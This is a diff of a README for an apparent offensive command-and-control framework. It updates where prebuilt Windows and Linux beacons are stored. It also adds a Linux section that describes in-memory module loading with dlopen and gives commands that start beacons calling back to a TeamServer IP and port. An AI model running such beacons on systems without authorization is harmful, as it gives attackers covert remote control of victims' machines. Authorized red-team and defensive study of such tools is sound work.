@@ -1,6 +1,6 @@
 # Windows Beacon
 
-Windows Beacons and command modules are compiled separately in another [project](https://github.com/maxDcb/C2Implant), but a compiled version is provided in ./Release/Beacons and ./Release/Modules to be able to use it directly.
+Windows Beacons and command modules are compiled separately in another [project](https://github.com/maxDcb/C2Implant), but a compiled version is provided in WindowsBeacons  and WindowsModules to be able to use it directly.
 
 ![image](https://github.com/user-attachments/assets/74474986-f5d1-45d6-8c4f-f1ec8f079aba)
 
@@ -29,6 +29,24 @@ AssemblyExec & Inject, that use Donut project, make it possible to launch EXE, D
 
 # Linux Beacon
 
-Windows Beacons and command modules are compiled separately in another [project](https://github.com/maxDcb/C2Implant), but a compiled version is provided in ./Release/Beacons and ./Release/Modules to be able to use it directly.
+Linux Beacons and command modules are compiled separately in another [project](https://github.com/maxDcb/C2LinuxImplant), but a compiled version is provided in LinuxBeacons and LinuxModules to be able to use it directly. It try to work in a similar fashion as the windows version.
+
 ![image](https://github.com/user-attachments/assets/1263f421-f1ac-4997-88d3-1a1ee3dd9d60)
+
+Linux beacon start with no module loaded. Modules are loaded at runtime using "dlopen" to load SO sent by the TeamServer to the beacon, the library are not written to disk but are loaded directly from memory.
+
+To launch a beacon available in LinuxBeacons use the following syntax on a Linux machine: 
+
+```
+./BeaconHttp IP_TEAMSERVER PORT_LISTENER http/https
+./BeaconHttp 10.10.52.5 8443 https
+./BeaconHttp 10.10.52.5 80 http
+./BeaconTcp 10.10.52.5 4444
+```
+
+## Caveat
+
+The binary are not statically linked with std so it could fail to start.
+
+![image](https://github.com/user-attachments/assets/b4ed975c-fd4f-450f-bf71-c6f58594d79d)
 
